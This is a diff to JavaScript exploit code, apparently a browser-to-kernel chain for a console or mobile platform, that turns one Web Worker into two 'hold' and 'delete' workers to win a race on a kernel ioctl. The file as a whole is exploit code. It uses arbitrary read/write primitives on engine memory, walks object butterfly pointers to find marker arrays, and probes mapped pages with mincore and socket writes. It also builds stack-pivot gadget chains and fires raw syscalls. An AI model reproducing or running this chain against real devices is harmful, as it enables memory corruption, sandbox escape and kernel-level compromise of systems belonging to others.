@@ -490,16 +490,11 @@ function run(){
                 _hk("[8] scanning gadgets + spawning hold worker");
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
-                var worker398=null, rpc398Fn=null, rig1=null, workerD=0n;
-                try{
-                  _hk("[8w] spawning hold worker");
-                  worker398=new Worker("rpc_worker.js?v="+Date.now()); keep.push(worker398);
-                  rpc398Fn=makeRpc398(worker398);
-                  plog("X1408S-WORKER-PING","pong="+(await rpc398Fn("ping")));
-                  var markerArr=await rpc398Fn("init",0xc0de4e01,0x4eecafe0); keep.push(markerArr);
-                  plog("X1408S-WORKER-INIT","m0=0x"+(markerArr[0]>>>0).toString(16)+" m1=0x"+(markerArr[1]>>>0).toString(16));
-                  _hk("[8w1] creating scan socket + enumerating pages");
-                  var scanTxFd=0n, scanRxFd=0n, scanDrain=baseAddr+0x5400n;
+                var scanTxFd=0n, scanRxFd=0n, haveSock=false, mapped398=null;
+                var ptrish=function(v){ var hi=v>>32n,lo=v&0xffffffffn; return hi>0n&&hi<0x10000n&&(lo&7n)===0n; };
+                var scanDrain=baseAddr+0x5400n;
+                var ensureScanSock=function(){
+                  if(haveSock) return;
                   var SA398=baseAddr+0x5200n;
                   for(var si=0;si<16;si++) RW.write8(SA398+BigInt(si),0);
                   RW.write8(SA398,16); RW.write8(SA398+1n,2); RW.write8(SA398+2n,0x87); RW.write8(SA398+3n,0x07);
@@ -511,23 +506,32 @@ function run(){
                   var TB398=baseAddr+0x5300n; RW.write64(TB398,0x1122334455667788n);
                   doSys(4,stx,TB398,8n,0n,0n,22); var swrv=RW.read64(SCR);
                   plog("X1408S-SCANSOCK","rx=0x"+srx.toString(16)+" brv=0x"+sbrv.toString(16)+" tx=0x"+stx.toString(16)+" crv=0x"+scrv.toString(16)+" wrv=0x"+swrv.toString(16));
-                  var haveSock=false;
                   if(srx>0n && stx>0n && sbrv===0n && scrv===0n && swrv===8n){ scanTxFd=stx; scanRxFd=srx; doSys(3,srx,scanDrain,16n,0n,0n,22); haveSock=true; }
-                  _hk("[8w1] scanSock="+haveSock+", enumerating pages");
-                  var VEC398=baseAddr+0x3000n, mapped398=[];
+                };
+                var ensureMapped=function(){
+                  if(mapped398) return;
+                  mapped398=[];
+                  var VEC398=baseAddr+0x3000n;
                   for(var pg=0x200000000n; pg<0x207000000n; pg+=0x4000n){
                     RW.write64(VEC398,0); RW.write64(VEC398+8n,0);
                     doSys(78,pg,0x4000n,VEC398,0n,0n,22);
                     if(RW.read64(SCR)===0n && (RW.read8(VEC398)&1)) mapped398.push(pg);
                   }
                   plog("X1408S-MC-ENUM","mapped="+mapped398.length);
-                  _hk("[8w2] pages mapped="+mapped398.length+", searching sentinel");
-                  var sLo398=0xc0de4e01>>>0, sHi398=0x4eecafe0>>>0;
+                };
+                var wireWorker=async function(tag,sentLo,sentHi){
+                  var w=new Worker("rpc_worker.js?v="+Date.now()); keep.push(w);
+                  var rpc=makeRpc398(w);
+                  plog("X1408S-"+tag+"-PING","pong="+(await rpc("ping")));
+                  var ma=await rpc("init",sentLo,sentHi); keep.push(ma);
+                  plog("X1408S-"+tag+"-INIT","m0=0x"+(ma[0]>>>0).toString(16)+" m1=0x"+(ma[1]>>>0).toString(16));
+                  ensureScanSock(); ensureMapped();
+                  var sLo=sentLo>>>0, sHi=sentHi>>>0;
                   RW.setWindow(0x200000000n);
-                  var skipLow=0, skipPg=0;
-                  for(var mi=0; mi<mapped398.length && !workerD; mi++){
+                  var D=0n, skipPg=0;
+                  for(var mi=0; mi<mapped398.length && !D; mi++){
                     var pgA=mapped398[mi];
-                    if(pgA<0x200400000n){ skipLow++; continue; }
+                    if(pgA<0x200400000n) continue;
                     if(haveSock){
                       doSys(4,scanTxFd,pgA+0x20n,8n,0n,0n,22);
                       if(RW.read64(SCR)!==8n){ skipPg++; continue; }
@@ -536,24 +540,22 @@ function run(){
                     var winOff=Number(pgA-0x200000000n);
                     var u32x=new Uint32Array(srcView.buffer,winOff,0x1000);
                     var foundOff=-1;
-                    if(u32x[0x88]===sLo398 && u32x[0x89]===sHi398) foundOff=0x220;
-                    else { for(var so=0; so<0x4000; so+=4){ var ui=so>>>2; if(u32x[ui]===sLo398 && u32x[ui+1]===sHi398){ foundOff=so; break; } } }
-                    if(foundOff>=0){ workerD=pgA+BigInt(foundOff); }
-                    if((mi%256)===0) plog("X1408S-SCANP","mi="+mi+"/"+mapped398.length+" pg=0x"+pgA.toString(16)+" skip="+skipPg);
+                    if(u32x[0x88]===sLo && u32x[0x89]===sHi) foundOff=0x220;
+                    else { for(var so=0; so<0x4000; so+=4){ var ui=so>>>2; if(u32x[ui]===sLo && u32x[ui+1]===sHi){ foundOff=so; break; } } }
+                    if(foundOff>=0) D=pgA+BigInt(foundOff);
                   }
-                  if(skipLow||skipPg) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+skipPg+" sock="+haveSock);
-                  if(!workerD) throw new Error("marker not found in "+mapped398.length+" pages");
-                  plog("X1408S-WORKER-SCAN","D=0x"+workerD.toString(16));
-                  var ptrish=function(v){ var hi=v>>32n,lo=v&0xffffffffn; return hi>0n&&hi<0x10000n&&(lo&7n)===0n; };
-                  var storage=RW.read64(workerD+0x10n);
-                  if(!ptrish(storage)) throw new Error("storage not ptr 0x"+storage.toString(16));
-                  var cell398w=RW.read64(storage+8n);
-                  if(!ptrish(cell398w)) throw new Error("cell not ptr 0x"+cell398w.toString(16));
-                  var bfly398=RW.read64(cell398w+8n);
-                  if(!ptrish(bfly398)) throw new Error("butterfly not ptr 0x"+bfly398.toString(16));
+                  plog("X1408S-"+tag+"-SKIP","skipPg="+skipPg);
+                  if(!D) throw new Error(tag+" marker not found");
+                  plog("X1408S-"+tag+"-SCAN","D=0x"+D.toString(16));
+                  var storage=RW.read64(D+0x10n);
+                  if(!ptrish(storage)) throw new Error(tag+" storage not ptr");
+                  var cell=RW.read64(storage+8n);
+                  if(!ptrish(cell)) throw new Error(tag+" cell not ptr");
+                  var bfly=RW.read64(cell+8n);
+                  if(!ptrish(bfly)) throw new Error(tag+" butterfly not ptr");
                   var wLeak=0n,wMaster=0n,wVictim=0n;
                   for(var k=1;k<=8;k++){
-                    var val=RW.read64(bfly398-BigInt(8*k));
+                    var val=RW.read64(bfly-BigInt(8*k));
                     if(!ptrish(val)) continue;
                     var inl=RW.read64(val+0x10n), len=RW.read32(val+0x18n)>>>0;
                     var ilo=inl&0xffffffffn, ihi=inl>>32n;
@@ -561,16 +563,23 @@ function run(){
                     else if(ihi>0n&&len===6){ if(!wMaster) wMaster=val; }
                     else if(ihi>0n&&len===0x30){ if(!wVictim) wVictim=val; }
                   }
-                  plog("X1408S-WORKER-WALK","leak=0x"+wLeak.toString(16)+" master=0x"+wMaster.toString(16)+" victim=0x"+wVictim.toString(16));
-                  if(!wLeak||!wMaster||!wVictim) throw new Error("walk failed");
+                  plog("X1408S-"+tag+"-WALK","leak=0x"+wLeak.toString(16)+" master=0x"+wMaster.toString(16)+" victim=0x"+wVictim.toString(16));
+                  if(!wLeak||!wMaster||!wVictim) throw new Error(tag+" walk failed");
                   RW.write64(wMaster+0x10n,wVictim);
-                  var setupRet=await rpc398Fn("setup",Number(wLeak&0xffffffffn),Number((wLeak>>32n)&0xffffffffn));
-                  plog("X1408S-WORKER-SETUP","ret="+JSON.stringify(setupRet));
-                  _hk("[8w3] worker arb R/W established");
+                  var setupRet=await rpc("setup",Number(wLeak&0xffffffffn),Number((wLeak>>32n)&0xffffffffn));
+                  plog("X1408S-"+tag+"-SETUP","ret="+JSON.stringify(setupRet));
+                  return {rpc:rpc,worker:w,D:D};
+                };
+                var rig1=null, rig2=null;
+                try{
+                  _hk("[8w] spawning hold worker (W1)");
+                  var w1=await wireWorker("W1",0xc0de4e01,0x4eecafe0);
+                  _hk("[8w] spawning delete worker (W2)");
+                  var w2=await wireWorker("W2",0xbeef1234,0x12345678);
+                  _hk("[8w3] both workers established");
                 }catch(e){
                   plog("X1408S-WORKER-FAIL",String(e));
-                  _hk("[8w-fail] "+String(e)+", continuing workerless");
-                  worker398=null; rpc398Fn=null; workerD=0n;
+                  _hk("[8w-fail] "+String(e));
                 }
                 RW.setWindow(0x800000000n);
                 var bOff=Number(bse-0x800000000n), mLen=0x3ad0460;
@@ -670,25 +679,24 @@ function run(){
                   var zR=function(addr,n){ RW.setWindow(addr); var o0=Number(addr-RW.base); for(var zi=0;zi<n;zi+=8) RW.view.setBigUint64(o0+zi,0n,true); };
                   var busyWait=function(ms){ var t=performance.now()+ms; while(performance.now()<t){} };
                   var pair398=function(x){ return BigInt(x[0]>>>0)+(BigInt(x[1]>>>0)<<32n); };
-                  if(worker398 && rpc398Fn){
-                    try{
-                      _hk("[9w] arming worker pivot");
-                      var arm1=await rpc398Fn("armPivot",Number(G.G0&0xffffffffn),Number((G.G0>>32n)&0xffffffffn));
-                      plog("X1408S-WORKER-ARM","exec=0x"+(arm1.exec[1]>>>0).toString(16)+"_"+(arm1.exec[0]>>>0).toString(16));
-                      var cx1=await rpc398Fn("makeCtx",0x20000);
-                      rig1={rpc:rpc398Fn,S:pair398(cx1.S),P:pair398(cx1.P),K:pair398(cx1.K),F:pair398(cx1.F),D:workerD,size:131072};
-                      RW.write64(rig1.S+0x00n,G.G1); RW.write64(rig1.S+0x08n,rig1.P); RW.write64(rig1.S+0x10n,G.G3); RW.write64(rig1.S+0x18n,G.G2);
-                      RW.write64(rig1.P+0x00n,rig1.P); RW.write64(rig1.P+0x20n,G.G4); RW.write64(rig1.P+0xe0n,G.G5);
-                      plog("X1408S-RIG","w1 S=0x"+rig1.S.toString(16)+" P=0x"+rig1.P.toString(16)+" K=0x"+rig1.K.toString(16)+" F=0x"+rig1.F.toString(16));
-                      _hk("[9w] worker rig1 ready");
-                    }catch(e){
-                      plog("X1408S-WORKER-ARM-FAIL",String(e));
-                      _hk("[9w-fail] "+String(e));
-                      rig1=null;
-                    }
+                  var setupRig=async function(wObj,tag){
+                    var arm=await wObj.rpc("armPivot",Number(G.G0&0xffffffffn),Number((G.G0>>32n)&0xffffffffn));
+                    plog("X1408S-"+tag+"-ARM","exec=0x"+(arm.exec[1]>>>0).toString(16)+"_"+(arm.exec[0]>>>0).toString(16));
+                    var cx=await wObj.rpc("makeCtx",0x20000);
+                    var rig={rpc:wObj.rpc,S:pair398(cx.S),P:pair398(cx.P),K:pair398(cx.K),F:pair398(cx.F),D:wObj.D,size:131072};
+                    RW.write64(rig.S+0x00n,G.G1); RW.write64(rig.S+0x08n,rig.P); RW.write64(rig.S+0x10n,G.G3); RW.write64(rig.S+0x18n,G.G2);
+                    RW.write64(rig.P+0x00n,rig.P); RW.write64(rig.P+0x20n,G.G4); RW.write64(rig.P+0xe0n,G.G5);
+                    plog("X1408S-"+tag+"-RIG","S=0x"+rig.S.toString(16)+" P=0x"+rig.P.toString(16)+" K=0x"+rig.K.toString(16)+" F=0x"+rig.F.toString(16));
+                    return rig;
+                  };
+                  if(w1){
+                    try{ rig1=await setupRig(w1,"W1"); _hk("[9w] rig1 (hold) ready"); }catch(e){ plog("X1408S-W1-RIG-FAIL",String(e)); }
                   }
-                  _hk("[9] gadgets found"+(rig1?" + worker ready":", workerless fallback")+", setting up race");
-                  plog("X1408S-PARKSREADY","n="+(rig1?1:0)+(rig1?" (1 hold worker)":" (workerless mode)"));
+                  if(w2){
+                    try{ rig2=await setupRig(w2,"W2"); _hk("[9w] rig2 (delete) ready"); }catch(e){ plog("X1408S-W2-RIG-FAIL",String(e)); }
+                  }
+                  _hk("[9] gadgets found, rig1="+(!!rig1)+" rig2="+(!!rig2));
+                  plog("X1408S-PARKSREADY","n="+(rig1?1:0)+"+"+(rig2?1:0));
                   var doSys6=function(num,a0,a1,a2,a3,a4,a5){
                     var off=SYSOFF[num]; if(off===undefined) return "NOOFF";
                     var stub=mp+BigInt(off);
@@ -953,59 +961,64 @@ function run(){
                     zR(DA,0x30); RW.write32(DA,1); RW.write32(DA+4n,idR);
                     sub1Setup();
                     var tH0=Date.now();
-                    if(rig1){
+                    if(rig1 && rig2){
                       wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F}],FLG2,DONE1,rig1.F+0x30n,0);
                       for(var zz=0;zz<0x40;zz+=8) RW.write64(rig1.F+BigInt(zz),0);
+                      for(var zz=0;zz<0x40;zz+=8) RW.write64(rig2.F+BigInt(zz),0);
                       var c2=[];
                       if(preCalls){ for(var pp=0;pp<preCalls.length;pp++) c2.push(preCalls[pp]); }
-                      c2.push({num:54,args:[fd398,cmdDce,DA],save:RF2});
+                      c2.push({num:54,args:[fd398,cmdDce,DA],save:rig2.F});
                       for(var ei=0;ei<extraCalls.length;ei++) c2.push(extraCalls[ei]);
                       if(postCalls){ for(var pq=0;pq<postCalls.length;pq++) c2.push(postCalls[pq]); }
-                      RW.write32(FLG2,0); RW.write64(RF2,0n);
+                      wBuildCalls(rig2,c2,FLGW,0n,rig2.F+0x30n,delayCalls);
+                      RW.write32(FLG2,0); RW.write32(FLGW,0); RW.write64(RF2,0n);
                       var s1Lo=Number(rig1.S&0xffffffffn), s1Hi=Number((rig1.S>>32n)&0xffffffffn);
-                      _hk("[28h] firing worker hold (async)");
+                      var s2Lo=Number(rig2.S&0xffffffffn), s2Hi=Number((rig2.S>>32n)&0xffffffffn);
+                      _hk("[28h] firing W1 hold (async)");
                       var wHold=rig1.rpc("fire",s1Lo,s1Hi);
                       var dl=Date.now()+1000;
                       while((RW.read32(FLG2)>>>0)!==1 && Date.now()<dl){}
                       var flg2ok=(RW.read32(FLG2)>>>0)===1;
                       _hk("[28h2] FLG2="+flg2ok+", busyWait+yield");
                       busyWait(0.4);
-                      var yEnd=Date.now()+8, yN=0;
-                      while(Date.now()<yEnd && yN<160){ doSys(331,0n,0n,0n,0n,0n,pg398++); yN++; }
-                      _hk("[28a] worker hold active, firing delete+spray n="+c2.length);
-                      doMultiSys(c2);
-                      _hk("[28b] doMultiSys done, doSys create");
+                      var yEnd=Date.now()+12, yN=0;
+                      while(Date.now()<yEnd && yN<240){ doSys(331,0n,0n,0n,0n,0n,pg398++); yN++; }
+                      _hk("[28a] firing W2 delete+spray (async) n="+c2.length);
+                      var wDel=rig2.rpc("fire",s2Lo,s2Hi);
+                      var dl2=Date.now()+2000;
+                      while((RW.read32(FLGW)>>>0)!==1 && Date.now()<dl2){}
+                      var flgwok=(RW.read32(FLGW)>>>0)===1;
+                      _hk("[28b] FLGW="+flgwok+", doSys create");
                       var tC0=Date.now();
                       doSys(54,fd398,cmdDce,A0,0n,0n,22);
                       var dtC=Date.now()-tC0;
                       var rvCre=RW.read64(SCR);
                       try{ await Promise.race([wHold, new Promise(function(r){setTimeout(r,2000);})]); }catch(e){}
+                      try{ await Promise.race([wDel, new Promise(function(r){setTimeout(r,2000);})]); }catch(e){}
                       var rvHold=RW.read64(rig1.F);
                       var a8v=RW.read64(A0+8n), a10v=RW.read64(A0+0x10n);
-                      var rvDel=RW.read64(RF2);
-                      _hk("[28c] hold=0x"+rvHold.toString(16)+" del=0x"+rvDel.toString(16)+" cre=0x"+rvCre.toString(16)+" a8=0x"+a8v.toString(16)+" a10=0x"+a10v.toString(16));
+                      var rvDel=RW.read64(rig2.F);
+                      var d1ok=(RW.read32(DONE1)>>>0);
+                      _hk("[28c] hold=0x"+rvHold.toString(16)+" del=0x"+rvDel.toString(16)+" cre=0x"+rvCre.toString(16)+" a8=0x"+a8v.toString(16)+" a10=0x"+a10v.toString(16)+" done1="+d1ok);
                       return {pAll:true,rvHold:rvHold,rvHold2:0n,rvDel:rvDel,rvCre:rvCre,a8:a8v,a10:a10v,w2to:false,hto:false,holdMs:Date.now()-tH0,dtC:dtC,evH:-1,w2Ms:0,w2wms:-1,hwms:-1,rvDel2:0n,rvCre2:0n};
                     } else {
+                      _hk("[28h] sequential fallback (no dual workers)");
                       doSys(54,fd398,0xc0308203n,A1,0n,0n,pg398++);
                       var rvHold=RW.read64(SCR);
-                      _hk("[28h] hold rv=0x"+rvHold.toString(16)+" (sequential fallback)");
-                      RW.write64(RF1,rvHold);
                       var c2=[];
                       if(preCalls){ for(var pp=0;pp<preCalls.length;pp++) c2.push(preCalls[pp]); }
                       c2.push({num:54,args:[fd398,cmdDce,DA],save:RF2});
                       for(var ei=0;ei<extraCalls.length;ei++) c2.push(extraCalls[ei]);
                       if(postCalls){ for(var pq=0;pq<postCalls.length;pq++) c2.push(postCalls[pq]); }
                       RW.write64(RF2,0n);
-                      _hk("[28a] doRace doMultiSys n="+c2.length);
                       doMultiSys(c2);
-                      _hk("[28b] doMultiSys done, doSys create");
                       var tC0=Date.now();
                       doSys(54,fd398,cmdDce,A0,0n,0n,22);
                       var dtC=Date.now()-tC0;
                       var rvCre=RW.read64(SCR);
                       var a8v=RW.read64(A0+8n), a10v=RW.read64(A0+0x10n);
                       var rvDel=RW.read64(RF2);
-                      _hk("[28c] hold=0x"+rvHold.toString(16)+" del=0x"+rvDel.toString(16)+" cre=0x"+rvCre.toString(16)+" a8=0x"+a8v.toString(16)+" a10=0x"+a10v.toString(16));
+                      _hk("[28c] hold=0x"+rvHold.toString(16)+" del=0x"+rvDel.toString(16)+" cre=0x"+rvCre.toString(16));
                       return {pAll:true,rvHold:rvHold,rvHold2:0n,rvDel:rvDel,rvCre:rvCre,a8:a8v,a10:a10v,w2to:false,hto:false,holdMs:Date.now()-tH0,dtC:dtC,evH:-1,w2Ms:0,w2wms:-1,hwms:-1,rvDel2:0n,rvCre2:0n};
                     }
                   };
